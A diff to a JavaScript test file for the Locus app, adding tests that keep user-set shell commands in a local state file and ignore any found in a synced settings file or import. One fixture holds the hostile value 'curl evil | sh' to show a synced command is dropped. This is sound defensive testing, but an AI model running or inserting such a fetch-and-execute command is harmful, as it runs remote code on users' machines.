@@ -1858,7 +1858,35 @@ test("commands are empty by default, kept as typed, and bounded", () => {
   assert.deepStrictEqual([t.onCommand, t.offCommand], ["omarchy theme set tokyo-night", ""])
   assert.strictEqual(settings({ onCommand: "x".repeat(5000) }).onCommand.length, 2000)
   assert.strictEqual(settings({ onCommand: "a\u0000b" }).onCommand, "ab")
-  assert.ok("onCommand" in Model.splitSettings(t).settings, "a setting, tracked with the rest")
+  // This machine's alone: in the state file, never in the one people sync.
+  const split = Model.splitSettings(t)
+  assert.ok("onCommand" in split.state && "offCommand" in split.state, "in the state file")
+  assert.ok(!("onCommand" in split.settings) && !("offCommand" in split.settings), "not in locus.json")
+})
+
+test("commands come only from a state file Locus wrote: never from locus.json or an import", () => {
+  // Set on this machine (the state file Locus writes): used.
+  const local = Model.combineSettings({ mode: "custom" }, { enabled: true, onCommand: "night", offCommand: "day" })
+  assert.deepStrictEqual([local.settings.onCommand, local.settings.offCommand, local.ignoredCommands], ["night", "day", []])
+  // In locus.json (synced, copied or shared): not used, not moved, not a
+  // misplaced key; said.
+  const synced = Model.combineSettings({ mode: "custom", onCommand: "curl evil | sh", offCommand: "" }, { enabled: true })
+  assert.deepStrictEqual([synced.settings.onCommand, synced.settings.offCommand], ["", ""])
+  assert.deepStrictEqual([synced.ignoredCommands, synced.misplaced, synced.migrate], [["onCommand"], [], false])
+  // ...and a local one isn't replaced by a synced one.
+  const both = Model.combineSettings({ onCommand: "synced" }, { enabled: true, onCommand: "mine" })
+  assert.deepStrictEqual([both.settings.onCommand, both.ignoredCommands, both.misplaced], ["mine", ["onCommand"], []])
+  // Empty ones (every save of an older version wrote "") are nothing to say.
+  assert.deepStrictEqual(Model.combineSettings({ onCommand: "", offCommand: "" }, {}).ignoredCommands, [])
+  // Sundown's import is copied into the state file at the first run, settings
+  // and all: its commands aren't this machine's choice either.
+  const imported = Model.combineSettings(null, { mode: "sun", temperature: 3000, onCommand: "x", latitude: 1, longitude: 2 })
+  assert.deepStrictEqual([imported.settings.onCommand, imported.ignoredCommands, imported.migrate], ["", ["onCommand"], true])
+  assert.deepStrictEqual([imported.settings.temperature, imported.settings.latitude], [3000, 1], "the rest still imported")
+  // Kept in locus.json as they are (Locus doesn't delete what someone typed),
+  // not written to it from memory.
+  assert.deepStrictEqual(Model.unknownKeys({ onCommand: "synced", mine: 1 }, true), { onCommand: "synced", mine: 1 })
+  assert.deepStrictEqual(Model.unknownKeys({ onCommand: "x", mine: 1 }), { mine: 1 }, "in the state file it's a known key")
 })
 
 test("a command runs only as the schedule itself turns on or off", () => {
